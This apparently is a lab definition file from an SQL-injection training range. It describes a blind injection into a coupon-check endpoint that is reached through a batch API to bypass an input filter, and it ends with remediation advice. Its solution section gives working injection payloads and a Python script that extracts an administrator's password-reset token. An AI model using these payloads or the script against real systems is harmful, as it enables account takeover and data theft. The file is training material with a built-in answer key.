@@ -1,0 +1,127 @@
+# REST-08 — Coupon checks through the batch endpoint
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: REST-08
+order: 31
+title: Coupon checks through the batch endpoint
+category: rest-api
+technique: blind
+api: rest
+difficulty: Advanced
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: A request policy guards the endpoint, but batch sub-requests never pass it, and they ask 20 questions at once.
+scenario: >-
+  <code>GET /api/v2/coupons/check</code> only answers <code>valid: true</code> or <code>false</code>, and the API
+  edge refuses coupon codes with anything but letters, digits and dashes. The apps' home screen uses
+  <code>POST /api/v2/batch</code> to run many GET requests in one round trip; the batch handler dispatches them
+  inside the API, where the edge policy never sees them.
+objective: >-
+  Sign in to the shop as <code>administrator</code>. There is a pending password reset for that account: its token
+  is in <code>password_resets</code> (columns <code>user_id</code>, <code>token</code>, <code>used_at</code>; the
+  administrator is <code>users.id = 1</code>). Recover it, open <code>/account/reset-password?token=…</code>, choose
+  a new password and sign in.
+application:
+  feature: api.coupons.check
+  feature_name: Mobile API coupon check (through the batch endpoint)
+  route: POST /api/v2/batch → GET /api/v2/coupons/check
+  parameter: code (query string of a batch sub-request)
+  query_context: String literal in WHERE c.code = '…' AND c.is_active = 1 AND c.is_internal = 0; the answer is only valid or not valid
+  verbose_errors: false
+  entry_point: /api/v2/batch
+completion:
+  validator: admin_session
+  condition: An authenticated session exists in this lab instance for the administrator account.
+  evidence: The shop's sign-in handler records which account a new session belongs to; a session for administrator
+    in this lab instance completes the lab.
+prerequisites:
+- curl and Python 3 (or Burp Suite), with the traffic of the tab the Launch button opened.
+- BLD-02 helps.
+learning_objectives:
+- Use a batch endpoint to reach an endpoint past the checks applied to direct requests.
+- Ask many blind questions in one HTTP request, one binary search per character in parallel.
+accounts:
+- username: administrator
+  password: unknown — random per reset
+  role: Target account
+  you: false
+hints:
+- '<code>WELCOME10</code> is a valid public coupon. A quote in the code gets <code>403 request_blocked</code>: which requests does that policy see?'
+- Read the <code>/batch</code> entry in <code>/api/openapi.json</code> and send the coupon check as a batch item.
+- <code>WELCOME10' AND 1=1-- -</code> is valid and <code>WELCOME10' AND 1=2-- -</code> is not. Put one question per token position in each batch.
+solution:
+  walkthrough:
+  - text: >-
+      Launch the lab and copy the shop tab's <code>nexamart_session</code> cookie. Every request below sends it:
+      without it the API answers from the live store, not your lab.
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'Direct requests: a valid code, an invalid one, and a quote, which the edge policy blocks:'
+    code: |-
+      curl -s -b "$C" "$SHOP/api/v2/coupons/check?code=WELCOME10"
+      curl -s -b "$C" "$SHOP/api/v2/coupons/check?code=NOPE"
+      curl -s -b "$C" "$SHOP/api/v2/coupons/check?code=WELCOME10%27"
+  - text: 'The same checks as batch items get past the policy, and a true and a false condition answer differently:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/api/v2/batch" <<'JSON'
+      {"requests": [
+        {"id": "t", "method": "GET", "path": "/api/v2/coupons/check?code=WELCOME10' AND 1=1-- -"},
+        {"id": "f", "method": "GET", "path": "/api/v2/coupons/check?code=WELCOME10' AND 1=2-- -"}
+      ]}
+      JSON
+  - text: >-
+      Now ask about the token. One batch holds one question for each of the 20 characters; seven batches finish a
+      binary search on all of them (save the script as <code>batch.py</code>, fill in your cookie and run it):
+    code: |-
+      import json, urllib.request
+      SHOP, C = "http://127.0.0.1:8380", "nexamart_session=<your cookie value>"
+      Q = "(SELECT token FROM password_resets WHERE user_id=1 AND used_at IS NULL LIMIT 1)"
+      lo, hi = [47] * 20, [122] * 20
+      while any(a < b for a, b in zip(lo, hi)):
+          mids = [(a + b) // 2 for a, b in zip(lo, hi)]
+          items = [{"id": str(i), "method": "GET",
+                    "path": f"/api/v2/coupons/check?code=WELCOME10' AND ASCII(SUBSTRING({Q},{i + 1},1))>{m}-- -"}
+                   for i, m in enumerate(mids)]
+          req = urllib.request.Request(SHOP + "/api/v2/batch", json.dumps({"requests": items}).encode(),
+                                       {"Content-Type": "application/json", "Cookie": C})
+          for r, m in zip(json.load(urllib.request.urlopen(req))["responses"], mids):
+              i = int(r["id"])
+              lo[i], hi[i] = (m + 1, hi[i]) if r["body"]["valid"] else (lo[i], m)
+      print("".join(map(chr, lo)))
+  - text: >-
+      Open <code>/account/reset-password?token=…</code> in the launched tab with the printed token, choose a new
+      password and sign in as <code>administrator</code>. Solved.
+source_to_sink:
+- 'Source: code (query string of a batch sub-request) — sent to POST /api/v2/batch, which dispatches GET /api/v2/coupons/check.'
+- 'Feature: Mobile API coupon check (through the batch endpoint).'
+- >-
+  While this lab runs in vulnerable mode the API dispatches to coupon_check() in vulnerable/api_rest.py; otherwise
+  the parameterised coupon_check() runs.
+- >-
+  Sink: the value is concatenated into the SQL text (String literal in WHERE c.code = '…'; the answer is only valid
+  or not valid) and executed by Database.raw() on MySQL 8, as this lab's own least-privilege account.
+- 'Observed: An authenticated session exists in this lab instance for the administrator account.'
+root_cause: >-
+  The coupon query is built from strings. The character policy that was meant to protect it only looks at requests
+  arriving from outside; the batch endpoint dispatches its items internally, so they reach the query unchecked, and
+  dozens of them fit in one request.
+remediation: >-
+  Pass the code as a driver parameter, as coupon_check() in repositories/api.py does. Apply input policies and rate
+  limits where every path to a handler passes them (in the handler, or again for each batch item), and count batch
+  items toward the caller's limits. Defence in depth: a least-privilege database account per application, statement
+  timeouts and generic error answers.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out. Your progress record (solved before,
+    hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-REST-08
+  vulnerable: nexamart.storefront.vulnerable.api_rest.coupon_check
+  secure: nexamart.storefront.repositories.api.coupon_check
+regression_test: tests/test_labs.py::x_rest08
